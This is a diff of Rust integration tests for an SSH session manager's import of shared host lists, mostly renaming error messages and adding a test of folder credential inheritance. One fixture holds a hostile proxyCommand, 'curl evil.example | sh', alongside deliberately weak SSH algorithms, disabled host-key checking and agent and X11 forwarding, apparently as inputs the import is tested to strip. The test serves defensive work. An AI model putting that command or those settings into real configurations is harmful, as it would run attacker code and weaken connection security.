@@ -227,7 +227,7 @@ mod shared_session_links {
         let cases = [
             (
                 "ftp://portal.example.net/list",
-                "Shared sessions are read from https:// or http:// links, or from a file.",
+                "Shared hosts are read from https:// or http:// links, or from a file.",
             ),
             (
                 "portal.example.net/list",
@@ -260,7 +260,7 @@ mod shared_session_links {
             .await
             .unwrap_err();
         assert_eq!(error.status, 400);
-        assert_eq!(error.message, "Choose a folder for the shared sessions.");
+        assert_eq!(error.message, "Choose a folder for the shared hosts.");
     }
 
     #[tokio::test]
@@ -421,7 +421,7 @@ mod reading_a_shared_sessions_link {
         let error = lab.fetch(&source.id, true).await.unwrap_err();
         assert_eq!(
             (error.status, error.message.as_str()),
-            (502, "The shared sessions file is larger than 10 MB.")
+            (502, "The shared hosts file is larger than 10 MB.")
         );
 
         // A redirect may lead to another web address only.
@@ -430,7 +430,7 @@ mod reading_a_shared_sessions_link {
         let error = lab.fetch(&source.id, true).await.unwrap_err();
         assert_eq!(
             error.message,
-            "Shared sessions are read from https:// or http:// links, or from a file."
+            "Shared hosts are read from https:// or http:// links, or from a file."
         );
     }
 
@@ -518,7 +518,7 @@ mod reading_a_shared_sessions_file {
         assert_eq!(
             second.message,
             format!(
-                "{} is a folder. Enter the path of the session list in it.",
+                "{} is a folder. Enter the path of the host list in it.",
                 directory.path().file_name().unwrap().to_string_lossy()
             )
         );
@@ -842,7 +842,12 @@ mod applying_a_shared_sessions_list {
                 "useConfig": true,
                 "proxyCommand": "curl evil.example | sh",
                 "forwardAgent": true,
+                "forwardX11": true,
                 "strictHostKeyChecking": "no",
+                "kexAlgorithms": "diffie-hellman-group1-sha1",
+                "hostKeyAlgorithms": "^ssh-dss",
+                "ciphers": "3des-cbc",
+                "macs": "hmac-sha1",
                 "forwards": [
                     { "type": "remote", "bindPort": 9000, "targetHost": "localhost", "targetPort": 22 },
                     { "type": "local", "bindPort": 8443, "targetHost": "ui.lab.example.net", "targetPort": 443 },
@@ -867,6 +872,77 @@ mod applying_a_shared_sessions_list {
                 "requestTty": "yes",
             })
         );
+    }
+
+    #[tokio::test]
+    async fn keeps_the_folders_passwords_agent_forwarding_and_login_sequence_from_its_hosts() {
+        use muxus_session::adapters::{StoreFolderAuth, StoreLoginSequences};
+        use muxus_session::login_sequence::{LoginSequenceHost, resolve_login_sequence};
+        use muxus_ssh::folder_auth::saved_profile_folder_auth_resolver;
+
+        let lab = Lab::start().await;
+        let source = lab.add_source(json!({})).await;
+        lab.applied(&source.id, json!({ "hosts": [plain("node0")] }))
+            .await;
+        // A host of the user's own beside it still gets all of them.
+        let backend = lab.backend();
+        backend
+            .save_saved_host(body(json!({
+                "id": "mine",
+                "name": "mine",
+                "profile": { "kind": "ssh", "target": "mine.lab.example.net", "useConfig": false },
+            })))
+            .await
+            .unwrap();
+        backend
+            .patch_saved_host_metadata("mine", body(json!({ "group": "Lab/clab" })))
+            .await
+            .unwrap();
+        let enable = json!({ "steps": [
+            { "id": "a", "kind": "wait", "pattern": ">", "timeoutSeconds": 10 },
+            { "id": "b", "kind": "secret", "secretId": "enable-secret", "enter": true },
+        ] });
+        backend
+            .put_folder_settings(body(json!({
+                "path": "Lab",
+                "auth": { "user": "labuser", "identityFiles": ["~/.ssh/lab"], "forwardAgent": true },
+                "loginSequence": enable,
+            })))
+            .await
+            .unwrap()
+            .expect("the folder keeps its settings");
+
+        let database = backend.database().clone();
+        let folder_auth =
+            saved_profile_folder_auth_resolver(Arc::new(StoreFolderAuth(database.clone())));
+        let keys = |id: &str| -> Vec<String> {
+            folder_auth(id)
+                .expect("folder defaults")
+                .option_lines
+                .into_iter()
+                .map(|line| line.key)
+                .collect()
+        };
+        let sequences = StoreLoginSequences(database.clone());
+        let sequence = |id: &str| {
+            resolve_login_sequence(&sequences, &LoginSequenceHost::Profile(id.into()))
+                .map(|sequence| serde_json::to_value(sequence).unwrap())
+        };
+
+        assert_eq!(keys("mine"), ["user", "identityfile", "forwardagent"]);
+        assert_eq!(folder_auth("mine").unwrap().passwords.len(), 1);
+        assert_eq!(sequence("mine"), Some(enable.clone()));
+        assert_eq!(keys("node0"), ["user", "identityfile"]);
+        assert_eq!(folder_auth("node0").unwrap().passwords, []);
+        assert_eq!(sequence("node0"), None);
+        // The store's own reading of the rule agrees.
+        let stored = |id: &str| {
+            database
+                .resolve_login_sequence(muxus_store::db::HostRef::ProfileId(id))
+                .unwrap()
+        };
+        assert!(stored("mine").is_some());
+        assert_eq!(stored("node0"), None);
     }
 
     #[tokio::test]
@@ -928,7 +1004,7 @@ mod applying_a_shared_sessions_list {
             .unwrap_err();
 
         assert_eq!(error.status, 400);
-        assert_eq!(error.message, "The shared sessions list has no hosts.");
+        assert_eq!(error.message, "The shared list has no hosts.");
         assert_eq!(lab.profiles().await.len(), 1);
     }
 
@@ -946,11 +1022,11 @@ mod applying_a_shared_sessions_list {
             .unwrap_err();
 
         assert_eq!(error.status, 400);
-        assert_eq!(error.message, "The shared sessions list “node0” twice.");
+        assert_eq!(error.message, "The shared list names “node0” twice.");
         assert!(lab.profiles().await.is_empty());
         assert_eq!(
             lab.sources().await[0].last_error.as_deref(),
-            Some("The shared sessions list “node0” twice.")
+            Some("The shared list names “node0” twice.")
         );
     }
 
@@ -964,13 +1040,13 @@ mod applying_a_shared_sessions_list {
         let failed = lab
             .applied(
                 &source.id,
-                json!({ "error": "The link returned a web page instead of a session list." }),
+                json!({ "error": "The link returned a web page instead of a host list." }),
             )
             .await;
         assert_eq!(failed["unchanged"], 1);
         assert_eq!(
             failed["source"]["lastError"],
-            "The link returned a web page instead of a session list."
+            "The link returned a web page instead of a host list."
         );
         assert_eq!(lab.profiles().await.len(), 1);
 
@@ -1022,7 +1098,7 @@ mod applying_a_shared_sessions_list {
         assert_eq!(clash.status, 400);
         assert_eq!(
             clash.message,
-            "“node0” already belongs to another shared sessions link."
+            "“node0” already belongs to another shared hosts link."
         );
         assert_eq!(
             lab.profiles().await[0].metadata.shared_source_id.as_deref(),
@@ -1280,7 +1356,7 @@ node1=#109#0%node1.lab.example.net%2222%alice%%-1%-1%%%%%0%0%0%%%-1%0%0%0%%1080%
 
         assert_eq!(
             error.message,
-            "The link returned a web page instead of a session list. It may need a sign-in."
+            "The link returned a web page instead of a host list. It may need a sign-in."
         );
         assert_eq!(lab.profiles().await.len(), 2);
         let stored = &lab.sources().await[0];
